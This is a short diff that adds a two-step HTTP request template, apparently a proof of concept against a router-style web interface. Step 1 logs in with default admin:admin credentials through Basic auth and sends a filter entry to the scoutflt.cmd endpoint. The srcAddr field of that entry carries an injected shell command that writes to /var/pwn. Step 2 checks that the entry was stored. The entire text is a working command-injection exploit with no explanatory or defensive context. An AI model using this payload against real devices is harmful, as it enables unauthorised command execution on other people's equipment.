@@ -1,0 +1,14 @@
+[Step 1 写入带注入的过滤条目]
+GET /scoutflt.cmd?action=add&fltName=f1&protocol=1&srcAddr=1.2.3.4%3Bid%3E/var/pwn%3B%23&srcPort=1&dstAddr=0.0.0.0&dstPort=1 HTTP/1.1
+Host: {{target}}
+Authorization: Basic YWRtaW46YWRtaW4=
+Content-Length: 0
+Connection: close
+
+
+[Step 2 确认条目已存储]
+GET /scoutflt.cmd?action=view HTTP/1.1
+Host: {{target}}
+Authorization: Basic YWRtaW46YWRtaW4=
+Content-Length: 0
+Connection: close
